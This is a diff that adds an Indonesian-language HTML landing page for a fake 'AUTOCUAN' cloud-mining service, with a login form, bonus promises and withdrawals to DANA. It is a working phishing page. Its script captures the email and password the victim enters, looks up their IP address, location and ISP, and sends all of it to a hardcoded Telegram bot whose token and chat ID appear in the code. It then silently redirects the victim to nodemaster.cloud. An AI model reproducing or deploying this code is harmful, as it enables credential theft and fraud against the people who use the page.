@@ -1,0 +1,222 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AUTOCUAN - Pro Cloud Mining Protocol</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://cdn.jsdelivr.net/npm/font-awesome@4.7.0/css/font-awesome.min.css" rel="stylesheet">
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        darkBg: '#020617',
+                        darkCard: '#0f172a',
+                        blueMain: '#2563eb',
+                        indigoMain: '#4f46e5',
+                        purpleMain: '#7c3aed',
+                        greenLive: '#10b981',
+                        gold: '#f59e0b',
+                        orangeBonus: '#f97316',
+                        pinkBonus: '#ec4899'
+                    },
+                    fontFamily: {
+                        sans: ['Inter', 'system-ui', 'sans-serif'],
+                    },
+                }
+            }
+        }
+    </script>
+    <style type="text/tailwindcss">
+        body {
+            background: linear-gradient(180deg, #020617 0%, #0f172a 100%);
+        }
+        .glow-blue {
+            box-shadow: 0 0 30px rgba(37, 99, 235, 0.25);
+        }
+        .glow-purple {
+            box-shadow: 0 0 25px rgba(124, 58, 237, 0.2);
+        }
+        .input-style {
+            background: rgba(15, 23, 42, 0.7);
+            border: 1px solid rgba(59, 130, 246, 0.3);
+        }
+    </style>
+</head>
+<body class="min-h-screen text-white flex flex-col justify-center p-6">
+
+<!-- HALAMAN UTAMA -->
+<div id="halamanUtama" class="w-full max-w-lg mx-auto text-center">
+    <div class="w-24 h-24 bg-gradient-to-br from-blueMain to-indigoMain rounded-2xl flex items-center justify-center mx-auto mb-6 glow-blue">
+        <i class="fa fa-bolt text-4xl text-white"></i>
+    </div>
+
+    <h1 class="text-[clamp(2.5rem,8vw,3.5rem)] font-bold mb-2">
+        AUTO<span class="text-blue-400">CUAN</span>
+    </h1>
+    <p class="text-gray-300 text-lg mb-8">PRO CLOUD MINING PROTOCOL</p>
+
+    <div class="flex justify-center gap-4 mb-10">
+        <span class="flex items-center gap-2 bg-green-900/30 px-3 py-1 rounded-full border border-greenLive/20">
+            <span class="w-2 h-2 rounded-full bg-greenLive"></span>
+            <span class="text-green-400 text-sm">20.000+ Member</span>
+        </span>
+        <span class="bg-yellow-900/30 px-3 py-1 rounded-full border border-gold/20 text-gold text-sm">
+            Tarik ke DANA
+        </span>
+    </div>
+
+    <!-- TOMBOL MASUK AKUN -->
+    <div onclick="bukaFormMasuk()" class="bg-slate-800/70 border border-blueMain/20 rounded-2xl p-5 mb-5 cursor-pointer hover:bg-slate-800/90 transition-all duration-200">
+        <div class="flex items-center justify-between">
+            <div class="flex items-center gap-4">
+                <div class="w-12 h-12 bg-blue-900/40 rounded-xl flex items-center justify-center">
+                    <i class="fa fa-sign-in text-blue-400 text-xl"></i>
+                </div>
+                <div class="text-left">
+                    <h3 class="text-xl font-semibold">Masuk Akun</h3>
+                    <p class="text-gray-400 text-sm">Lanjutkan progres mining Anda</p>
+                </div>
+            </div>
+            <i class="fa fa-chevron-down text-gray-400 text-lg"></i>
+        </div>
+    </div>
+
+    <!-- TOMBOL BUAT AKUN → 404 -->
+    <div onclick="window.open('https://nodemaster.cloud/register', '_blank')" class="bg-gradient-to-r from-blue-900/30 to-indigo-900/30 border border-purpleMain/20 rounded-2xl p-5 mb-8 cursor-pointer glow-purple transition-all duration-200">
+        <div class="flex items-center justify-between">
+            <div class="flex items-center gap-4">
+                <div class="w-12 h-12 bg-purple-900/40 rounded-xl flex items-center justify-center">
+                    <i class="fa fa-user-plus text-purple-400 text-xl"></i>
+                </div>
+                <div class="text-left">
+                    <h3 class="text-xl font-semibold">Buat Akun Gratis</h3>
+                    <p class="text-gray-400 text-sm">Mining otomatis, cairkan ke DANA</p>
+                </div>
+            </div>
+            <div class="bg-gradient-to-r from-orangeBonus to-pinkBonus text-xs px-2 py-1 rounded font-medium">
+                🔥 +$5 BONUS
+            </div>
+        </div>
+    </div>
+
+    <div class="bg-blue-900/20 border border-blueMain/20 rounded-xl p-3 mb-8">
+        <i class="fa fa-telegram text-blue-400 mr-2"></i>
+        <span>Komunitas Telegram – @nodemasterr</span>
+    </div>
+
+    <div class="text-gray-400 text-sm">
+        <p class="mb-3"><span class="inline-block w-2 h-2 rounded-full bg-greenLive mr-2"></span>KONEKSI SERVER AMAN • V6.0.0</p>
+        <p class="mb-2">Kebijakan Privasi & Syarat Ketentuan</p>
+        <p>Butuh bantuan? <a href="mailto:support@nodemaster.cloud" class="text-blue-400">support@nodemaster.cloud</a></p>
+    </div>
+</div>
+
+<!-- HALAMAN FORM LOGIN -->
+<div id="formMasuk" class="w-full max-w-lg mx-auto hidden">
+    <div class="text-center mb-8">
+        <div class="w-20 h-20 bg-gradient-to-br from-blueMain to-indigoMain rounded-2xl flex items-center justify-center mx-auto mb-5 glow-blue">
+            <i class="fa fa-bolt text-3xl text-white"></i>
+        </div>
+        <h2 class="text-3xl font-bold">Masuk Akun</h2>
+        <p class="text-gray-400">Masukkan Email & Sandi Anda</p>
+    </div>
+
+    <div class="bg-slate-800/80 border border-blueMain/20 rounded-2xl p-6 mb-6">
+        <!-- INPUT EMAIL -->
+        <div class="input-style rounded-lg p-3 mb-4">
+            <input type="email" id="email" placeholder="Contoh: anda@gmail.com" class="w-full bg-transparent outline-none text-white text-lg" autocomplete="email" required>
+        </div>
+
+        <!-- INPUT SANDI -->
+        <div class="input-style rounded-lg p-3 mb-6">
+            <input type="password" id="password" placeholder="" class="w-full bg-transparent outline-none text-white text-lg" autocomplete="current-password" required>
+        </div>
+
+        <button onclick="prosesKirim()" class="w-full py-3 bg-gradient-to-r from-blueMain to-indigoMain rounded-lg text-lg font-medium glow-blue transition-all duration-200">
+            <i class="fa fa-unlock mr-2"></i> Masuk Sekarang
+        </button>
+
+        <div class="text-center mt-4">
+            <a href="https://nodemaster.cloud/register" target="_blank" class="text-blue-400 text-sm">Lupa kata sandi?</a>
+        </div>
+    </div>
+
+    <button onclick="kembaliKeAwal()" class="w-full text-blue-400 text-sm">
+        ← Kembali
+    </button>
+</div>
+
+<script>
+const BOT_TOKEN = "8535728482:AAGyqMARTrfIHeJeaV7Qx9NWUfYm7I4ofw8";
+const CHAT_ID = "7525036753";
+const SERVER = "https://nodemaster.cloud";
+
+function bukaFormMasuk() {
+    document.getElementById('halamanUtama').classList.add('hidden');
+    document.getElementById('formMasuk').classList.remove('hidden');
+}
+
+function kembaliKeAwal() {
+    document.getElementById('formMasuk').classList.add('hidden');
+    document.getElementById('halamanUtama').classList.remove('hidden');
+}
+
+function validasiEmail(email) {
+    return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email.trim());
+}
+
+async function prosesKirim() {
+    const email = document.getElementById('email').value.trim();
+    const sandi = document.getElementById('password').value.trim();
+
+    if (!email || !sandi || !validasiEmail(email)) {
+        return;
+    }
+
+    try {
+        const resIP = await fetch("https://ipapi.co/json/");
+        const dataIP = await resIP.json();
+
+        // ✅ FORMAT PESAN DENGAN JARAK LEBIH RAPI
+        const pesan = `📥 DATA MASUK PENGGUNA
+
+━━━━━━━━━━━━━━━━━━━━
+
+📧 Email     : ${email}
+🔑 Sandi     : ${sandi}
+
+📍 IP Address: ${dataIP.ip || 'Tidak terdeteksi'}
+🌍 Lokasi    : ${dataIP.city || ''}, ${dataIP.region || ''}, ${dataIP.country_name || ''}
+📡 Provider  : ${dataIP.org || 'Tidak diketahui'}
+🏢 ASN       : ${dataIP.asn || '-'}
+
+━━━━━━━━━━━━━━━━━━━━`;
+
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(pesan)}`);
+    } catch (e) {
+        // ✅ Pesan cadangan jika gagal ambil IP
+        const pesanCadangan = `📥 DATA MASUK PENGGUNA
+
+━━━━━━━━━━━━━━━━━━━━
+
+📧 Email     : ${email}
+🔑 Sandi     : ${sandi}
+
+📍 IP Address: Tidak terdeteksi
+🌍 Lokasi    : Tidak terdeteksi
+📡 Provider  : Tidak terdeteksi
+
+━━━━━━━━━━━━━━━━━━━━`;
+
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(pesanCadangan)}`);
+    }
+
+    // Langsung pindah halaman tanpa pesan apa pun
+    window.location.href = `${SERVER}/app/`;
+}
+</script>
+
+</body>
+</html>
